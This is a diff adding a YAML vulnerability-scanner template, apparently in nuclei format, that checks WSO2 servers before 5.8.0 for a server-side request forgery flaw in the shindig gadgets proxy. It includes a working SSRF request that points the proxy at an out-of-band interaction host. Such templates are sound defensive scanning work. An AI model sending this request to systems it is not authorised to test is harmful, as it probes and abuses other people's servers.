@@ -1,0 +1,34 @@
+id: WSO2-2019-0598
+name: WSO2 <5.8.0 - Server Side Request Forgery
+author: Amnotacat
+severity: medium
+description: WSO2 prior to version 5.8.0 is susceptible to a server-side request forgery vulnerability. This vulnerability can be exploited by misusing the UI gadgets loading capability of the shindig web application. An attacker can alter a specific URL in the request causing the server to initiate a GET request to the altered URL.
+tags:
+- ssrf
+- wso2
+- shindig
+- vuln
+- nuclei
+references:
+- https://docs.wso2.com/display/Security/Security+Advisory+WSO2-2019-0598
+info:
+  cwe-id: CWE-918
+  cvss-score: 6.8
+  cvss-metrics: CVSS:3.0/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:N/A:N
+  remediation: 'Upgrade the product version to 5.8.0 or higher.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /shindig/gadgets/proxy?container=default&url=http://oast.pro
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - Interactsh Server
+  - type: status
+    status:
+    - 200
